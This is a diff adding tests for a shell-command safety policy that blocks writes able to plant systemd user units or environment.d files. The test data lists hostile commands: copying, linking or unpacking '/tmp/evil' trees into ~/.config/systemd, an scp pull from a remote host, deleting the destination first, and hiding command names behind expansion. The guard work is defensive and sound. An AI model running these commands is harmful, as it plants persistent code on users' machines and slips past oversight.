@@ -5,9 +5,18 @@
 // line with a setter the hook does not follow, an operator the hook does not
 // compute, and command output are unknown: a write through one fails closed.
 
-import { describe, expect, it } from "bun:test";
-import { homedir, userInfo } from "os";
-import { basename, dirname } from "path";
+import { afterAll, describe, expect, it } from "bun:test";
+import {
+  existsSync,
+  lstatSync,
+  mkdirSync,
+  mkdtempSync,
+  rmSync,
+  statSync,
+  symlinkSync,
+} from "fs";
+import { homedir, tmpdir, userInfo } from "os";
+import { basename, dirname, join } from "path";
 import { STATE_ROOT } from "./config.ts";
 import { unitPrefixFor } from "./office-units.ts";
 import { evaluateProposedAction, type PolicyContext } from "./safety-policy.ts";
@@ -194,6 +203,167 @@ describe("a glob in a systemd unit path", () => {
     expect(decide("touch ~/.config/foo/*.conf", context).decision).toBe(
       "allow",
     );
+  });
+
+  // Below a directory whose systemd/ the user manager reads, every glob
+  // counts, ** too, and a tree copy, move or link writes every path below
+  // the name it makes (task ef364f13). The test home does not exist, so
+  // every destination below it is new.
+  it("runs with a test home that does not exist", () => {
+    expect(existsSync(HOME)).toBe(false);
+  });
+
+  it.each([
+    "cp -r /tmp/evil/systemd ~/.config/",
+    "rsync -a /tmp/evil/ ~/.config/",
+    "touch ~/.config/*/**",
+    "touch ~/.config/*/*/*",
+    "touch ~/.config/**",
+    "cp -r /tmp/evil/.config ~/",
+    "touch ~/.local/share/*/*/*",
+    "tar -xf /tmp/x.tar -C ~/.config",
+    "unzip /tmp/x.zip -d ~/.config",
+    "mv /tmp/evil/systemd ~/.config/",
+    "ln -s /tmp/evil/systemd ~/.config/",
+    "touch /etc/xdg/*/*/*",
+    `touch /run/user/${process.getuid?.()}/*/*/*`,
+    // The user manager reads the OS user's home, whatever the shell's is.
+    `touch ${home}/.config/*/*/*`,
+  ])(
+    "denies a path that can reach a unit or the environment: %p",
+    (command) => {
+      expect([unit, environment]).toContain(reason(command, context));
+    },
+  );
+
+  it.each([
+    "cp -a /tmp/evil/user ~/.config/systemd/",
+    "mv /tmp/evil/user ~/.config/systemd/",
+    "ln -s /tmp/evil/user ~/.config/systemd/",
+    // A destination that does not exist becomes the copy: user.control is
+    // the unit directory systemd reads first.
+    "cp -r /tmp/evil ~/.config/systemd/user.control",
+    "scp -r h:/evil ~/.config/systemd/user.control",
+    "mv /tmp/evil ~/.config/systemd/user.control",
+    "ln -s /tmp/evil ~/.config/systemd/user.control",
+  ])("denies a tree that can hold a unit: %p", (command) => {
+    expect(reason(command, context)).toBe(unit);
+  });
+
+  it("denies a glob that can name an environment.d file", () => {
+    expect(reason("touch ~/.config/*/x.conf", context)).toBe(environment);
+  });
+
+  it("reads XDG_CONFIG_HOME as a directory the user manager reads", () => {
+    const command = "touch /tmp/probe-xdg/*/x.conf";
+    const saved = process.env.XDG_CONFIG_HOME;
+    expect(decide(command, context).decision).toBe("allow");
+    process.env.XDG_CONFIG_HOME = "/tmp/probe-xdg";
+    try {
+      expect(reason(command, context)).toBe(environment);
+    } finally {
+      if (saved === undefined) delete process.env.XDG_CONFIG_HOME;
+      else process.env.XDG_CONFIG_HOME = saved;
+    }
+  });
+
+  it.each([
+    "touch ~/.config/foo/*.conf",
+    "touch ~/.config/foo/**",
+    // The glob of a folder alone is not a file in environment.d.
+    "touch ~/.config/*",
+    "touch ~/foo/**",
+    "touch /opt/*/*/*",
+    "cp -r src ~/proj/",
+    "rsync -a /tmp/x/ ~/proj/",
+  ])("allows %p", (command) => {
+    expect(decide(command, context).decision).toBe("allow");
+  });
+
+  describe("with a home that exists", () => {
+    // A copy into an existing directory writes below the source's name
+    // only, unless -T makes the destination the copy, or the line can
+    // remove or rename the destination first.
+    const real = mkdtempSync(join(tmpdir(), "t-ef364f13-home-"));
+    mkdirSync(join(real, ".config/systemd/user"), { recursive: true });
+    mkdirSync(join(real, ".config/systemd/user.control"));
+    const existing: PolicyContext = { ...context, shellHome: real };
+    afterAll(() => rmSync(real, { recursive: true, force: true }));
+
+    it("runs with the destinations in place", () => {
+      expect(existsSync(join(real, ".config/systemd/user"))).toBe(true);
+      expect(existsSync(join(real, ".config/systemd/user.control"))).toBe(true);
+    });
+
+    it.each([
+      "cp -r src ~/",
+      "mv notes.txt ~/",
+      "ln -s /tmp/x ~/",
+      "./build.sh && cp -r out ~/",
+      "cp -r ~/dotfiles/nvim ~/.config/",
+      "cp -r /tmp/evil ~/.config/systemd/user",
+      "cp -r /tmp/evil ~/.config/systemd/user.control",
+      "mv /tmp/evil ~/.config/systemd/user.control",
+      "ln -s /tmp/evil ~/.config/systemd/user.control",
+    ])("allows %p", (command) => {
+      expect(decide(command, existing).decision).toBe("allow");
+    });
+
+    it.each([
+      "cp -rT /tmp/evil ~/.config/systemd/user",
+      "cp -r --no-target-directory /tmp/evil ~/.config/systemd/user",
+      "mv -T /tmp/evil ~/.config/systemd/user",
+      "ln -sT /tmp/evil ~/.config/systemd/user",
+      "rmdir ~/.config/systemd/user.control; cp -r /tmp/evil ~/.config/systemd/user.control",
+      "rm -r ~/.config/systemd/user.control; cp -r /tmp/evil ~/.config/systemd/user.control",
+      "unlink ~/.config/systemd/user.control; cp -r /tmp/evil ~/.config/systemd/user.control",
+      "mv ~/.config/systemd/user.control /tmp/old; cp -r /tmp/evil ~/.config/systemd/user.control",
+      "find ~/.config/systemd/user.control -delete; cp -r /tmp/evil ~/.config/systemd/user.control",
+      "f=rmdir; $f ~/.config/systemd/user.control; cp -r /tmp/evil ~/.config/systemd/user.control",
+      // An absolute copy destination: a command an expansion names may
+      // change the directory, which refuses every relative target.
+      `$(echo rmdir) ~/.config/systemd/user.control; cp -r /tmp/evil ${real}/.config/systemd/user.control`,
+      "rename user.control old ~/.config/systemd/user.control; cp -r /tmp/evil ~/.config/systemd/user.control",
+      "cp -r /tmp/evil ~/.config/systemd/user.contro?",
+    ])("denies %p", (command) => {
+      expect(reason(command, existing)).toBe(unit);
+    });
+  });
+
+  describe("with a unit directory that is a link to a directory", () => {
+    // ln -n replaces a link to a directory instead of writing in it; cp,
+    // mv and a plain ln follow it.
+    const linked = mkdtempSync(join(tmpdir(), "t-ef364f13-linked-"));
+    mkdirSync(join(linked, "dotfiles/user"), { recursive: true });
+    mkdirSync(join(linked, ".config/systemd"), { recursive: true });
+    symlinkSync(
+      join(linked, "dotfiles/user"),
+      join(linked, ".config/systemd/user"),
+    );
+    const viaLink: PolicyContext = { ...context, shellHome: linked };
+    afterAll(() => rmSync(linked, { recursive: true, force: true }));
+
+    it("runs with the unit directory as a link to a directory", () => {
+      const path = join(linked, ".config/systemd/user");
+      expect(lstatSync(path).isSymbolicLink()).toBe(true);
+      expect(statSync(path).isDirectory()).toBe(true);
+    });
+
+    it.each([
+      "ln -s /tmp/evil ~/.config/systemd/user",
+      "ln -sf /tmp/evil ~/.config/systemd/user",
+      "cp -r /tmp/evil ~/.config/systemd/user",
+      "mv /tmp/evil ~/.config/systemd/user",
+    ])("allows %p", (command) => {
+      expect(decide(command, viaLink).decision).toBe("allow");
+    });
+
+    it.each([
+      "ln -sfn /tmp/evil ~/.config/systemd/user",
+      "ln -sf --no-dereference /tmp/evil ~/.config/systemd/user",
+    ])("denies %p", (command) => {
+      expect(reason(command, viaLink)).toBe(unit);
+    });
   });
 });
 
